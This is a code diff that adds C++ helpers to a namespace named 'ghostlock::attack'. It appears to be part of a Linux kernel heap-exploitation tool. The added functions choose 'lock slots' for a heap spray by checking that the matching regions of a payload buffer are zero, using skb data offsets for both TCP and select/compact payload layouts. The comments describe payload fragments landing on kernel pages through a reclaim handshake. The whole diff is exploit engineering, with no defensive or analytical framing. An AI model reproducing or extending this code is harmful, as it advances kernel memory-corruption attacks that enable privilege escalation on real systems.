@@ -77,6 +77,105 @@ namespace ghostlock::attack {
                kSprayLockSlotStride * (slot & (kSprayLockSlotRotation - 1u));
     }
 
+    /* pass6.1, trial-1 H1: the slot region is zero only if the reclaim
+ * handshake landed a payload frag on its 4K page (the landing is per-4K-page
+ * and unverified - DIAGNOSIS6.md §2). The one thing the code can read back is
+ * the payload image itself (heap.skb_buffer), so before depositing we verify
+ * that every source byte mapping to the candidate slot is zero and draw the
+ * next fresh slot otherwise - never proceed with a non-zero slot. */
+    inline constexpr std::size_t kSlotZeroOk = static_cast<std::size_t>(-1);
+    /* The window is not representable in the payload (bounds) - fail closed. */
+    inline constexpr std::size_t kSlotZeroUnknown = static_cast<std::size_t>(-2);
+
+    /* Offset of the first nonzero byte, or kSlotZeroOk when all zero. */
+    [[nodiscard]] inline std::size_t slot_region_first_nonzero(const void *window,
+                                                               std::size_t len) noexcept {
+        const auto *p = static_cast<const unsigned char *>(window);
+        for (std::size_t i = 0; i < len; i++) {
+            if (p[i] != 0) return i;
+        }
+        return kSlotZeroOk;
+    }
+
+    /* Landing-convention mirrors of kernel::SKB_DATA_DELTA / ORDER3_SIZE
+ * (kept kernel-free here; DIAGNOSIS6.md §2.1): the buffer offset that lands
+ * at page offset P is P - delta, per chunk. The select/compact and TCP
+ * payload layouts use different deltas and different stamp maps, so a slot
+ * source window is scanned under BOTH conventions and BOTH chunk copies. */
+    inline constexpr long long kPayloadDeltaSelect = -0xe80LL;
+    inline constexpr long long kPayloadDeltaTcp = 0;
+    inline constexpr std::size_t kPayloadChunkSize = 0x8000;
+    inline constexpr std::size_t kPayloadChunks = 2;
+
+    /* First nonzero byte over the slot's source windows (slot-relative
+ * offset), kSlotZeroOk when every window is zero, kSlotZeroUnknown when a
+ * window falls outside the payload buffer. */
+    [[nodiscard]] inline std::size_t slot_window_first_nonzero(
+            const void *payload, std::size_t payload_len,
+            std::uintptr_t slot_off) noexcept {
+        if (payload == nullptr) return kSlotZeroUnknown;
+        const auto *buf = static_cast<const unsigned char *>(payload);
+        const long long deltas[2] = {kPayloadDeltaSelect, kPayloadDeltaTcp};
+        for (long long delta : deltas) {
+            for (std::size_t chunk = 0; chunk < kPayloadChunks; chunk++) {
+                const long long buf_off =
+                        static_cast<long long>(slot_off) - delta +
+                        static_cast<long long>(chunk) *
+                                static_cast<long long>(kPayloadChunkSize);
+                if (buf_off < 0 ||
+                    static_cast<unsigned long long>(buf_off) +
+                                    kSprayLockSlotStride >
+                            payload_len) {
+                    return kSlotZeroUnknown;
+                }
+                const std::size_t nz = slot_region_first_nonzero(
+                        buf + buf_off, kSprayLockSlotStride);
+                if (nz != kSlotZeroOk) return nz;
+            }
+        }
+        return kSlotZeroOk;
+    }
+
+    struct LockSlotPick final {
+        std::uintptr_t slot; /* 0 when no candidate passed */
+        std::size_t bad_off; /* slot-relative first nonzero of the last reject */
+        int attempts;        /* candidates examined */
+        bool ok;
+    };
+
+    /* Bounded fail-closed slot selection: draw fresh slots (the draw callback
+     * owns the rotation and the budget charge) and accept the first whose
+     * source windows are all zero. report_reject(slot, bad_off) fires once per
+     * rejected candidate so the log keeps every attempt. */
+    template<typename SlotDraw, typename RejectReport>
+    [[nodiscard]] inline LockSlotPick pick_lock_slot(
+            std::uintptr_t page_base, SlotDraw draw_slot,
+            RejectReport report_reject,
+            const void *payload, std::size_t payload_len,
+            int max_attempts) noexcept {
+        LockSlotPick out{0, kSlotZeroOk, 0, false};
+        if (payload == nullptr || max_attempts <= 0) return out;
+        for (int a = 0; a < max_attempts; a++) {
+            const std::uintptr_t slot = draw_slot();
+            if (slot == 0) {
+                out.attempts = a;
+                out.bad_off = kSlotZeroUnknown;
+                return out;
+            }
+            out.attempts = a + 1;
+            const std::size_t bad = slot_window_first_nonzero(
+                    payload, payload_len, slot - page_base);
+            if (bad == kSlotZeroOk) {
+                out.slot = slot;
+                out.ok = true;
+                return out;
+            }
+            out.bad_off = bad;
+            report_reject(slot, bad);
+        }
+        return out;
+    }
+
     /* Hierarchy (first match wins): zero-va -> zero-page (pass6 hard-reject,
  * before any admit — a zero-page target must never be admitted as image or
  * sprayed) -> sprayed page -> detected image span (the pass4 span-guard
